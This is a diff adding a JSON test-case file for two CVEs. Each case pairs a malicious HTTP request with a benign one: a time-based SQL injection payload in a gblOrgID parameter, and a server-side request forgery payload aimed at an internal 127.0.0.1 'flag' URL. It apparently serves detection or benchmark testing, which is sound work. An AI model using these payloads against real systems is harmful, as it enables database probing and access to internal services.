@@ -1,0 +1,40 @@
+[
+  {
+    "id": "CVE-2025-13788",
+    "cases": [
+      {
+        "attack": {
+          "method": "GET",
+          "url": "/tools/upgradeattribute.php?gblOrgID=1%27%20AND%20SLEEP%285%29--",
+          "body": null,
+          "headers": {}
+        },
+        "normal": {
+          "method": "GET",
+          "url": "/tools/upgradeattribute.php?gblOrgID=10086",
+          "body": null,
+          "headers": {}
+        }
+      }
+    ]
+  },
+  {
+    "id": "CVE-2025-13814",
+    "cases": [
+      {
+        "attack": {
+          "method": "POST",
+          "url": "/file/uploadPicsByUrl?url=http%3A%2F%2F127.0.0.1%3A8080%2Fflag",
+          "body": null,
+          "headers": {}
+        },
+        "normal": {
+          "method": "POST",
+          "url": "/file/uploadPicsByUrl?url=https%3A%2F%2Fexample.com%2Fpic.jpg",
+          "body": null,
+          "headers": {}
+        }
+      }
+    ]
+  }
+]
